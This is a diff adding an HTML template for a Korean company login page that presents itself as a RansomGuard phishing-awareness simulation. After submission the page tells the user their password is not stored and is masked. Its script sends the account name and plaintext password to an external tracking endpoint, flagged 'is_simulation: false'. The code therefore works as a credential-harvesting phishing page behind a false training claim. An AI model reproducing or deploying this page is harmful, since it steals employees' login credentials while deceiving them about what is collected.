@@ -1,0 +1,148 @@
+<!DOCTYPE html>
+<html lang="ko">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <title>{{ heading }}</title>
+    <style>
+        :root {
+            --accent: {{ accent }};
+            --bg: #0f172a;
+            --card: #ffffff;
+            --text: #1e293b;
+            --muted: #64748b;
+            --border: #e2e8f0;
+        }
+        * { box-sizing: border-box; }
+        body {
+            margin: 0;
+            min-height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            background: linear-gradient(135deg, #1e293b 0%, #0f172a 100%);
+            font-family: 'Apple SD Gothic Neo', 'Malgun Gothic', Arial, sans-serif;
+            color: var(--text);
+            padding: 16px;
+        }
+        .card {
+            width: 100%;
+            max-width: 420px;
+            background: var(--card);
+            border-radius: 14px;
+            box-shadow: 0 24px 60px rgba(0, 0, 0, 0.45);
+            overflow: hidden;
+        }
+        .card__head {
+            background: var(--accent);
+            color: #fff;
+            padding: 28px 32px 22px;
+        }
+        .card__head h1 { margin: 0; font-size: 1.25rem; }
+        .card__head p { margin: 8px 0 0; font-size: 0.85rem; opacity: 0.9; }
+        form { padding: 28px 32px 32px; }
+        label { display: block; font-size: 0.82rem; color: var(--muted); margin: 0 0 6px; }
+        .field { margin-bottom: 18px; }
+        input[type="text"], input[type="email"], input[type="password"] {
+            width: 100%;
+            padding: 12px 14px;
+            border: 1px solid var(--border);
+            border-radius: 8px;
+            font-size: 0.95rem;
+            color: var(--text);
+            background: #f8fafc;
+        }
+        input:focus { outline: 2px solid var(--accent); background: #fff; }
+        button {
+            width: 100%;
+            padding: 13px;
+            border: none;
+            border-radius: 8px;
+            background: var(--accent);
+            color: #fff;
+            font-size: 1rem;
+            font-weight: 700;
+            cursor: pointer;
+        }
+        button:disabled { opacity: 0.6; cursor: default; }
+        .hint { margin-top: 16px; font-size: 0.75rem; color: var(--muted); text-align: center; }
+        .result {
+            display: none;
+            padding: 32px;
+            text-align: center;
+        }
+        .result.show { display: block; }
+        .result .icon {
+            width: 72px; height: 72px; line-height: 72px;
+            margin: 0 auto 18px;
+            border-radius: 50%;
+            background: #dcfce7; color: #16a34a;
+            font-size: 2rem;
+        }
+        .result h2 { margin: 0 0 10px; color: #16a34a; font-size: 1.3rem; }
+        .result p { margin: 6px 0; color: var(--muted); font-size: 0.9rem; line-height: 1.6; }
+        .result .warn { color: #b91c1c; font-weight: 600; }
+    </style>
+</head>
+<body>
+    <div class="card">
+        <div id="formView">
+            <div class="card__head">
+                <h1>{{ heading }}</h1>
+                <p>{{ subheading }}</p>
+            </div>
+            <form id="loginForm" autocomplete="off">
+                <div class="field">
+                    <label for="account">사내 계정 (이메일/아이디)</label>
+                    <input type="text" id="account" name="account" placeholder="name@company.com" required>
+                </div>
+                <div class="field">
+                    <label for="password">비밀번호</label>
+                    <input type="password" id="password" name="password" placeholder="비밀번호를 입력하세요" required>
+                </div>
+                <button type="submit" id="submitBtn">{{ cta }}</button>
+                <div class="hint">본 페이지는 사내 보안 인식 훈련의 일부입니다.</div>
+            </form>
+        </div>
+
+        <div class="result" id="resultView">
+            <div class="icon">&#9888;</div>
+            <h2>보안 훈련 알림</h2>
+            <p class="warn">방금 실제 피싱 공격이었다면 귀하의 계정 정보가 유출되었을 것입니다.</p>
+            <p>이 페이지는 <strong>RansomGuard 보안 인식 훈련</strong>의 모의 피싱 페이지입니다.
+               입력하신 비밀번호는 저장되지 않으며(마스킹 처리), 훈련 결과에만 반영됩니다.</p>
+            <p>출처가 불분명한 메일의 링크와 로그인 요청은 항상 의심하시기 바랍니다.</p>
+        </div>
+    </div>
+
+    <script>
+        const TRACK_URL = "{{ api_base }}/track/submit";
+        const TOKEN = "{{ token }}";
+        const form = document.getElementById('loginForm');
+        const btn = document.getElementById('submitBtn');
+
+        form.addEventListener('submit', async (e) => {
+            e.preventDefault();
+            btn.disabled = true;
+            const account = document.getElementById('account').value;
+            const password = document.getElementById('password').value;
+            try {
+                await fetch(TRACK_URL, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        token: TOKEN,
+                        is_simulation: false,
+                        submitted_email_or_id: account,
+                        submitted_password: password
+                    })
+                });
+            } catch (err) {
+                console.error(err);
+            }
+            document.getElementById('formView').style.display = 'none';
+            document.getElementById('resultView').classList.add('show');
+        });
+    </script>
+</body>
+</html>
